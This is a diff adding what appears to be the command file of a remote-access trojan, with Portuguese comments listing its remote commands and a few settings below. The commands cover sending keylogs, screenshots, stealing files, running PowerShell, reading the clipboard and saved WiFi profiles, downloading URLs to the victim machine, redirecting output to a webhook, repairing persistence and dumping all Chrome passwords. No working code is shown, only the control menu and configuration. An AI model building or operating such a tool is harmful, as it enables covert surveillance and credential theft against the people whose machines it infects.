@@ -1,0 +1,33 @@
+# ping        ver se responde
+# ver         versao e id
+# who         host, user, IP, OS, uptime
+# dump        envia o keylog pendente
+# shot        print
+# ls:C:\p     mostra pasta
+# get:C:\f    envia ficheiro
+# find:nome   procura pastas
+# findf:nome  procura ficheiros
+# sh:cmd      executa PowerShell
+# clip        area de transferencia
+# proc        25 processos com mais CPU
+# wifi        perfis WiFi guardados
+# beep        bip
+# lock        bloqueia sessao
+# dl:url      descarrega URL para a maquina
+# shut        relatorio de sessao agora
+# sleep       suspende
+# reboot      reinicia
+# update      actualiza
+# uninstall   apaga tudo
+# webhook:url muda destino
+# zip:pasta   compacta pasta
+# persist     repara
+# chrome      guarda todas as palavras passe
+
+id=1
+cmd=ping
+log=1
+live=0
+hb=1
+shot=0
+shotmin=5
